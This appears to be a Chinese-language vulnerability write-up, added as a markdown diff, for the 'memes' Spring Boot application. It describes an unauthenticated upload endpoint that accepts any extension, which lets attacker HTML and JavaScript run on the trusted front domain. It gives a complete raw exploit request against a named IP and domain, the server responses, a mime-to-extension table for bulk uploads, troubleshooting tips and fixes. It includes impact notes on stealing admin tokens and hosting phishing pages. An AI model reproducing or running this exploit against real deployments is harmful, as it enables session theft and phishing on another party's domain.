@@ -1,0 +1,86 @@
+# memes（Spring Boot com.memes）POST /api/media 匿名任意扩展名上传 → 受信域同源 HTML/JS 执行
+
+## 1. 指纹与定位
+- 后端是 Spring Boot，`com.memes` 包，常见部署在非标端口（本例 `20.24.211.216:8081`），前端是独立域名（本例 `https://memeap.smone.us`）。
+- 路由发现渠道：泄露的 `/actuator/mappings` 直接列出 `POST /api/media`；或从源码仓库（GitHub `wangzhigang1999/memes`）读 controller。
+- 源码依据（master）：
+  - `MediaContentController#upload` 未标 `@AuthRequired`
+  - `RequestInterceptor` 对 `/**` 只校验请求头 `uuid` 非空（`/api/admin`、`OPTIONS`、静态资源、dev 环境下才真正校验）
+  - Auth 切面只拦截带 `@AuthRequired` 的方法
+  - `StorageService.getExtension(mime)` = `mime.split("/")` 的末段
+  - `MediaContentServiceImpl` 只要求 mime 首段是 `IMAGE` 或 `TEXT`
+  - 落盘目录 `./memes/`，命名 `<epoch_ms>-<uuid>.<ext>`，由前端域静态托管
+
+结论：`uuid` 头 ≠ 认证，只当一个非空字符串检查；扩展名完全由客户端提供的 `mime` 参数决定。
+
+## 2. 前置条件
+- API 端口可达（无需账号、无需 token、无需 Cookie）
+- `uuid` 头任意非空值
+- `mime` 首段必须是 `image` 或 `text`
+- 想拿到可执行落地页就选 `image/html`（→ `.html`）；`text/html` 因首段是 text，部分构建会走不落盘分支
+
+## 3. 复现请求（原始报文）
+```
+POST /api/media HTTP/1.1
+Host: 20.24.211.216:8081
+uuid: 11111111-1111-1111-1111-111111111111
+Content-Type: multipart/form-data; boundary=----b
+
+------b
+Content-Disposition: form-data; name="mime"
+
+image/html
+------b
+Content-Disposition: form-data; name="file"; filename="probe.html"
+Content-Type: image/html
+
+<!doctype html><script>document.title="PWNED_"+location.host;</script>
+------b--
+```
+响应：
+```
+HTTP/1.1 200
+{"data":{"id":237,"dataType":"IMAGE","dataContent":"https://memeap.smone.us/1794528233506-2e8be032-2afb-4fa7-9a00-2188362c76ad.html","status":null},"message":"success","status":200}
+```
+回访：
+```
+GET /1794528233506-2e8be032-2afb-4fa7-9a00-2188362c76ad.html HTTP/1.1
+Host: memeap.smone.us
+```
+```
+HTTP/2 200
+server: cloudflare
+content-type: text/html
+content-length: 149
+
+<!doctype html><html><head><title>ARTEX-PROBE</title></head><body><script>document.title="PWNED_"+location.host;</script></body></html>
+```
+
+## 4. 判据（三件套缺一不成立）
+1. 上传返回 `status:200` + `data.dataContent` 是公网绝对 URL
+2. 回访该 URL 的 `content-type` 为 `text/html`（不是 `attachment` / `octet-stream`）
+3. 回访 body 与上传字节一致，且浏览器中脚本在同源执行（document.title 被改写）
+
+## 5. 影响
+- 受信域上的任意 HTML/JS：可读同源 `localStorage` 里的会话/管理员 token（fetch 同源接口带 credentials）
+- 无认证写入面本身可作为后续持久化落点（批量写入任意文本/二进制污染站点）
+- 受信域钓鱼页面托管（域名证书与品牌都是对方的）
+
+## 6. 批量与扩展名推导
+- URL 规则：`https://<FRONT_DOMAIN>/<epoch_ms>-<uploader_uuid>.<ext>`
+- `image/html` → `.html`；`image/svg+xml` → `.svg`；`image/x-javascript` → `.js`（按 mime 末段类推）
+- 每次上传都会在 `id` 上自增，可用来判断是否真的落库
+
+## 7. 失败原因排查
+| 现象 | 原因 |
+|---|---|
+| 401/403 | 该部署确实加了鉴权，或 `uuid` 头缺失/空串 |
+| 400 / Upload failed | `mime` 首段不是 `image`/`text`（例如 `application/html`） |
+| 200 但无 URL | `text/*` 分支未落盘，改 `image/html` |
+| 回访 404 | 静态托管与 API 不是同一主机/域，按响应里的绝对 URL 访问 |
+| 回访 type 不对 | 反代加了 `X-Content-Type-Options`/强制 attachment，只能当文件托管 |
+
+## 8. 修复
+- `POST /api/media` 加鉴权；`uuid` 不能当认证凭据
+- 上传白名单限定扩展名，强制 `Content-Disposition: attachment`
+- 静态资源放到独立不可执行域名（不带 Cookie、不与主站同源）
